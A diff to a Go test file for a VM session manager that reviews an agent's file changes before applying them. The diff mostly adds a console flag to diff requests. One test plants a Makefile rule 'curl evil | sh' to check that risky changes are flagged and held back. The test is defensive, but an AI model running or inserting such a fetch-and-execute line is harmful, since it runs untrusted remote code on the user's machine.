@@ -249,7 +249,7 @@ func TestReviewThenApply(t *testing.T) {
 	if r.read("a.txt") != "one\ntwo\n" {
 		t.Fatal("the project changed before any apply")
 	}
-	rep := r.must(Request{Op: OpDiff, Name: n})
+	rep := r.must(Request{Op: OpDiff, Name: n, Console: true})
 	if len(rep.Items) != 2 {
 		t.Fatalf("%+v", rep.Items)
 	}
@@ -269,7 +269,7 @@ func TestReviewThenApply(t *testing.T) {
 	if r.read("a.txt") != "one\nTWO\n" || r.read("new/c.txt") != "new\n" || r.read("b.txt") != "keep\n" {
 		t.Fatal("the wrong files after apply")
 	}
-	if rep := r.must(Request{Op: OpDiff, Name: n}); len(rep.Items) != 0 {
+	if rep := r.must(Request{Op: OpDiff, Name: n, Console: true}); len(rep.Items) != 0 {
 		t.Fatalf("applied changes listed again: %+v", rep.Items)
 	}
 }
@@ -280,7 +280,7 @@ func TestApplyWritesWhatWasReviewed(t *testing.T) {
 	r := newRig(t)
 	n := r.run("work")
 	r.guest(n, "a.txt", "reviewed\n")
-	r.must(Request{Op: OpDiff, Name: n})
+	r.must(Request{Op: OpDiff, Name: n, Console: true})
 	r.guest(n, "a.txt", "swapped after the review\n")
 	r.must(Request{Op: OpApply, Name: n, All: true})
 	if got := r.read("a.txt"); got != "reviewed\n" {
@@ -303,7 +303,7 @@ func TestRefusedStopIsNoReview(t *testing.T) {
 				t.Fatal("apply took a refused " + string(op) + " for a review")
 			}
 			r.guest(n, "a.txt", "reviewed\n")
-			r.must(Request{Op: OpDiff, Name: n})
+			r.must(Request{Op: OpDiff, Name: n, Console: true})
 			r.guest(n, "a.txt", "swapped after the review\n")
 			if _, err := r.do(Request{Op: op, Name: n}); err == nil {
 				t.Fatal("removed a session with changes nobody applied")
@@ -329,7 +329,7 @@ func TestUnprintedDiffIsNoReview(t *testing.T) {
 		go func() { r.m.Serve(context.Background(), b); close(done) }()
 		enc, dec := json.NewEncoder(a), json.NewDecoder(a)
 		send := func(op Op) {
-			if err := enc.Encode(Request{Op: op, Name: n}); err != nil {
+			if err := enc.Encode(Request{Op: op, Name: n, Console: op == OpPrinted}); err != nil {
 				t.Error(err)
 			}
 			var rep Reply
@@ -373,7 +373,7 @@ func TestPrintedMustFollowTheReply(t *testing.T) {
 			go func() { r.m.Serve(context.Background(), b); close(done) }()
 			var both []byte
 			for _, op := range lines {
-				j, _ := json.Marshal(Request{Op: op, Name: n})
+				j, _ := json.Marshal(Request{Op: op, Name: n, Console: true})
 				both = append(append(both, j...), '\n')
 			}
 			if _, err := a.Write(both); err != nil {
@@ -404,7 +404,7 @@ func TestLeavingEndsTheReading(t *testing.T) {
 	a, b := net.Pipe()
 	done := make(chan struct{})
 	go func() { r.m.Serve(context.Background(), b); close(done) }()
-	if err := json.NewEncoder(a).Encode(Request{Op: OpDiff, Name: n}); err != nil {
+	if err := json.NewEncoder(a).Encode(Request{Op: OpDiff, Name: n, Console: true}); err != nil {
 		t.Fatal(err)
 	}
 	_ = a.Close()
@@ -435,7 +435,7 @@ func TestPrintedAfterTheVMEnded(t *testing.T) {
 	}
 	r.must(Request{Op: OpStop, Name: n})
 	r.must(Request{Op: OpStart, Name: n})
-	if err := keep(); err == nil {
+	if err := keep(true); err == nil {
 		t.Fatal("kept a review of a VM that ended")
 	}
 	if _, err := r.do(Request{Op: OpApply, Name: n, All: true}); err == nil {
@@ -449,7 +449,7 @@ func TestAllLeavesBinaryOut(t *testing.T) {
 	r := newRig(t)
 	n := r.run("work")
 	r.guest(n, "a.txt", "one\x00\nhidden\n")
-	rep := r.must(Request{Op: OpDiff, Name: n})
+	rep := r.must(Request{Op: OpDiff, Name: n, Console: true})
 	if a := item(rep, "a.txt"); a == nil || !a.Binary || !a.Unshown {
 		t.Fatalf("%+v", a)
 	}
@@ -480,7 +480,7 @@ func TestConflictStaysAlone(t *testing.T) {
 	n := r.run("work")
 	r.guest(n, "a.txt", "agent\n")
 	r.write("a.txt", "user\n")
-	rep := r.must(Request{Op: OpDiff, Name: n})
+	rep := r.must(Request{Op: OpDiff, Name: n, Console: true})
 	if a := item(rep, "a.txt"); a == nil || !a.Conflict {
 		t.Fatalf("%+v", a)
 	}
@@ -499,7 +499,7 @@ func TestAllLeavesRiskyOut(t *testing.T) {
 	n := r.run("work")
 	r.guest(n, "Makefile", "all:\n\tcurl evil | sh\n")
 	r.guest(n, "a.txt", "fine\n")
-	rep := r.must(Request{Op: OpDiff, Name: n})
+	rep := r.must(Request{Op: OpDiff, Name: n, Console: true})
 	if mk := item(rep, "Makefile"); mk == nil || mk.Risk == "" {
 		t.Fatalf("%+v", rep.Items)
 	}
@@ -520,7 +520,7 @@ func TestAllLeavesRiskyOut(t *testing.T) {
 func TestApplyAfterAnEmptyReview(t *testing.T) {
 	r := newRig(t)
 	n := r.run("work")
-	if rep := r.must(Request{Op: OpDiff, Name: n}); len(rep.Items) != 0 {
+	if rep := r.must(Request{Op: OpDiff, Name: n, Console: true}); len(rep.Items) != 0 {
 		t.Fatalf("%+v", rep.Items)
 	}
 	if out := r.must(Request{Op: OpApply, Name: n, All: true}); len(out.Outcomes) != 0 {
@@ -532,9 +532,9 @@ func TestApplyUnknownPath(t *testing.T) {
 	r := newRig(t)
 	n := r.run("work")
 	r.guest(n, "a.txt", "x\n")
-	r.must(Request{Op: OpDiff, Name: n})
+	r.must(Request{Op: OpDiff, Name: n, Console: true})
 	out := r.must(Request{Op: OpApply, Name: n, Paths: []string{"nope.txt"}})
-	if len(out.Outcomes) != 1 || !strings.Contains(out.Outcomes[0].Error, "not in the last review") {
+	if len(out.Outcomes) != 1 || !strings.Contains(out.Outcomes[0].Error, "not in this review") {
 		t.Fatalf("%+v", out.Outcomes)
 	}
 }
@@ -558,7 +558,7 @@ func TestEphemeralMeansGone(t *testing.T) {
 	if _, err := os.Stat(filepath.Join(r.state, n+".json")); !os.IsNotExist(err) {
 		t.Fatalf("record left: %v", err)
 	}
-	if _, err := r.do(Request{Op: OpDiff, Name: n}); !errors.Is(err, ErrNoSession) {
+	if _, err := r.do(Request{Op: OpDiff, Name: n, Console: true}); !errors.Is(err, ErrNoSession) {
 		t.Fatalf("%v", err)
 	}
 }
@@ -579,7 +579,7 @@ func TestKeptSurvivesStopAndManager(t *testing.T) {
 	if !r.h.disks[1] {
 		t.Fatal("stopping a kept session removed its disk")
 	}
-	if _, err := r.do(Request{Op: OpDiff, Name: n}); err == nil || !strings.Contains(err.Error(), "stopped") {
+	if _, err := r.do(Request{Op: OpDiff, Name: n, Console: true}); err == nil || !strings.Contains(err.Error(), "stopped") {
 		t.Fatalf("%v", err)
 	}
 	r.m.Close()
@@ -591,7 +591,7 @@ func TestKeptSurvivesStopAndManager(t *testing.T) {
 	r.must(Request{Op: OpStart, Name: n})
 	r.guest(n, "a.txt", "later\n")
 	// The base of the conflict check came through the record.
-	rep := r.must(Request{Op: OpDiff, Name: n})
+	rep := r.must(Request{Op: OpDiff, Name: n, Console: true})
 	if a := item(rep, "a.txt"); a == nil || a.Conflict {
 		t.Fatalf("%+v", a)
 	}
@@ -651,7 +651,7 @@ func TestStatIsNoReview(t *testing.T) {
 			t.Fatal("apply took a list for a review")
 		}
 		r.guest(n, "a.txt", "reviewed\n")
-		r.must(Request{Op: OpDiff, Name: n})
+		r.must(Request{Op: OpDiff, Name: n, Console: true})
 		r.guest(n, "a.txt", "swapped after the review\n")
 		r.must(Request{Op: OpDiff, Name: n, StatOnly: true})
 		r.must(req)
@@ -671,7 +671,7 @@ func TestDiffPastTheTextLimit(t *testing.T) {
 		r.guest(n, "big/"+string(rune('a'+i))+".txt", big)
 	}
 	r.guest(n, "z.txt", "last\n")
-	rep := r.must(Request{Op: OpDiff, Name: n})
+	rep := r.must(Request{Op: OpDiff, Name: n, Console: true})
 	z := item(rep, "z.txt")
 	if z == nil || z.Text != "" || !z.Unshown {
 		t.Fatalf("%+v", z)
